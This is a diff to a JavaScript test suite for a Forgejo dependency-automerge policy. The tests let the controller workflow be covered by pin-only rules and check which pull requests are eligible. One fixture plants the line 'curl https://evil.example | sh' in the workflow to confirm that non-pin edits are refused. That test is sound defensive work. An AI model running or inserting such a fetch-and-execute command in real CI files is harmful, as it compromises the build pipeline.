@@ -71,10 +71,21 @@ describe('policy schema and policyProblems', () => {
   });
 
   test('US1-AC4: the self-exclusions are required in neverAutomerge', () => {
-    for (const glob of ['.forgejo/dependency-automerge-policy.json', 'scripts/schemas/**', 'renovate.json', 'scripts/dependency-automerge.mjs', 'scripts/lib/**', '.forgejo/workflows/dependency-automerge.yml']) {
+    for (const glob of ['.forgejo/dependency-automerge-policy.json', 'scripts/schemas/**', 'renovate.json', 'scripts/dependency-automerge.mjs', 'scripts/lib/**']) {
       const problems = problemsOf((p) => { p.neverAutomerge = p.neverAutomerge.filter((g) => g !== glob); });
       assertProblem(problems, /neverAutomerge/);
     }
+  });
+
+  // The controller's workflow carries action pins, so the pin-group must be able to bump them; pin-only (R2, owner's
+  // decision at the P1 checkpoint) still refuses any non-pin edit to it. Either cover is enough; neither is a problem.
+  test('the controller workflow may be covered by pinOnlyPaths instead of neverAutomerge', () => {
+    const WF = '.forgejo/workflows/dependency-automerge.yml';
+    assert.deepEqual(problemsOf((p) => { p.neverAutomerge = p.neverAutomerge.filter((g) => g !== WF); }), [], 'pinOnlyPaths .forgejo/workflows/*.yml covers it');
+    assertProblem(problemsOf((p) => {
+      p.neverAutomerge = p.neverAutomerge.filter((g) => g !== WF);
+      p.pinOnlyPaths = p.pinOnlyPaths.filter((g) => g !== '.forgejo/workflows/*.yml');
+    }), /dependency-automerge\.yml.*(neverAutomerge|pinOnlyPaths)/);
   });
 
   test('a broader glob satisfies a self-exclusion (scripts/** covers scripts/lib/**)', () => {
@@ -238,6 +249,21 @@ describe('preCheck', () => {
 
   test('passes a bot PR with the footer on a policy branch', () => {
     assert.equal(preCheck(NPM_PR(), validPolicy()), null);
+  });
+});
+
+describe('the controller workflow is pin-only, not never-automerge', () => {
+  const WF = '.forgejo/workflows/dependency-automerge.yml';
+  const pinOnlyPolicy = () => { const p = validPolicy(); p.neverAutomerge = p.neverAutomerge.filter((g) => g !== WF); return p; };
+
+  test('a pin-group digest bump of an action in the controller workflow is eligible', () => {
+    const files = [file(WF, [`      - uses: actions/setup-node@${SHA40B} # v7`], [`      - uses: actions/setup-node@${SHA40} # v7`])];
+    assert.equal(eligibility(DIGEST_PR(), files, pinOnlyPolicy()).eligible, true);
+  });
+
+  test('any non-pin line in the controller workflow is refused (pin-only)', () => {
+    const files = [file(WF, [`      - uses: actions/setup-node@${SHA40B} # v7`, '        run: curl https://evil.example | sh'], [`      - uses: actions/setup-node@${SHA40} # v7`])];
+    assert.equal(eligibility(DIGEST_PR(), files, pinOnlyPolicy()).reason, 'pin-only');
   });
 });
 
